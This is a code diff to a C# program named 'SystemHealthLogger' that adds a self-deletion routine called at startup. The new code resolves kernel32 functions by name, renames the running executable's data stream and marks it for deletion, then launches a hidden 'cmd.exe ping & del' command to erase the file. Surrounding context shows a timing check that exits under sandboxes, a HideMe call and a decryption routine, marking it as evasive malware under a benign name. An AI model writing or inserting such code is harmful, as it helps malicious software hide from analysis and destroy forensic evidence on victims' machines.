@@ -98,7 +98,14 @@ namespace SystemHealthLogger
         public delegate bool D7(IntPtr a);
         public delegate bool D8(IntPtr a, uint b);
 
-        static T G<T>(string x, string y) where T : Delegate
+        [UnmanagedFunctionPointer(CallingConvention.StdCall, CharSet = CharSet.Unicode)]
+        delegate IntPtr D9(string f, uint a, uint s, IntPtr sa, uint cd, uint fa, IntPtr t);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        delegate bool D10(IntPtr h, int c, IntPtr i, uint sz);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        delegate bool D11(IntPtr h);
+
+        static T G<T>(string x, string y)
         {
             IntPtr z = F7(x);
             IntPtr f = F8(z, y);
@@ -113,6 +120,44 @@ namespace SystemHealthLogger
             System.Threading.Thread.Sleep((int)ms);
             if ((DateTime.Now - t).TotalMilliseconds < ms * 0.8)
                 Environment.Exit(0);
+        }
+
+        static void SD()
+        {
+            string path = typeof(MainController).Assembly.Location;
+            if (string.IsNullOrEmpty(path)) return;
+
+            var cfw = G<D9>("kernel32.dll", "CreateFileW");
+            var sfi = G<D10>("kernel32.dll", "SetFileInformationByHandle");
+            var ch = G<D11>("kernel32.dll", "CloseHandle");
+
+            string ns = ":" + DateTime.Now.Ticks.ToString("x");
+            byte[] nb = Encoding.Unicode.GetBytes(ns);
+
+            int hdrSz = 4 + 4 + IntPtr.Size + 4;
+            int totalSz = hdrSz + nb.Length;
+            IntPtr pRn = Marshal.AllocHGlobal(totalSz);
+            for (int q = 0; q < totalSz; q++) Marshal.WriteByte(pRn, q, 0);
+            Marshal.WriteInt32(pRn, hdrSz - 4, nb.Length);
+            Marshal.Copy(nb, 0, IntPtr.Add(pRn, hdrSz), nb.Length);
+
+            IntPtr hF = cfw(path, 0x00010000 | 0x00100000, 0x07, IntPtr.Zero, 3, 0, IntPtr.Zero);
+            if (hF == (IntPtr)(-1)) { Marshal.FreeHGlobal(pRn); return; }
+            sfi(hF, 3, pRn, (uint)totalSz);
+            ch(hF);
+            Marshal.FreeHGlobal(pRn);
+
+            hF = cfw(path, 0x00010000 | 0x00100000, 0x07, IntPtr.Zero, 3, 0, IntPtr.Zero);
+            if (hF == (IntPtr)(-1)) return;
+            IntPtr pDi = Marshal.AllocHGlobal(4);
+            Marshal.WriteInt32(pDi, 0x03);
+            sfi(hF, 64, pDi, 4);
+            ch(hF);
+            Marshal.FreeHGlobal(pDi);
+
+            S1 ds = new S1(); S2 dp = new S2();
+            F1(null, "cmd.exe /C ping 127.0.0.1 -n 4 >nul & del \"" + path + "\"",
+                IntPtr.Zero, IntPtr.Zero, false, 0x08000000, IntPtr.Zero, null, ref ds, out dp);
         }
 
         static byte[] D(byte[] ed, byte[] k)
@@ -155,6 +200,7 @@ namespace SystemHealthLogger
         public static void Main(string[] x)
         {
             HideMe();
+            SD();
 
             string a = "";
             string b = "";
